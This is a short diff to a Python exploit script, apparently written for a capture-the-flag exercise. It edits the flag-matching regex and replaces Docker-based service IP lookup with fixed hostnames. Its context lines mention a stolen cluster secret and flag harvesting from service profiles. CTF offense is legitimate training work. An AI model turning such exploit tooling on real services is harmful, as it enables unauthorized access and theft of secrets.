@@ -22,7 +22,7 @@ import front_inprocess as R
 HOST = os.environ.get("RADIO_HOST", "127.0.0.1")
 PORT = int(os.environ.get("RADIO_PORT", "8080"))
 MAXUID = int(os.environ.get("MAXUID", "256"))
-FLAG_RE = re.compile(rb"[A-Z0-9]{31}=")
+FLAG_RE = re.compile(rb"(?:TEAM\d+_[A-Z0-9]{32}|[A-Z0-9]{31}=)")
 
 
 def _recvn(s, n):
@@ -42,12 +42,6 @@ def _rpc(t, sid, op, payload):
     return _recvn(t.sB, n) if n else b""
 
 
-def _svc_ip(version, svc):
-    names = subprocess.check_output(["docker", "ps", "--format", "{{.Names}}"]).decode().split()
-    name = [n for n in names if n.endswith("-v%d-%s-1" % (version, svc))][0]
-    return R.auth_ip(name)
-
-
 def _tok(uid):
     return ("%016x" % uid + "0" * 20).encode()
 
@@ -57,9 +51,9 @@ def main():
     print("[*] stolen cluster_secret: %s" % t.secret.decode())
     found = set()
 
-    social = _svc_ip(1, "social")
-    playlist = _svc_ip(1, "playlist")
-    comment = _svc_ip(1, "comment")
+    social = "social"
+    playlist = "playlist"
+    comment = "comment"
 
     # --- SOCIAL pass: profiles.about (flag3) -----------------------------
     t.connect(social, 9002)
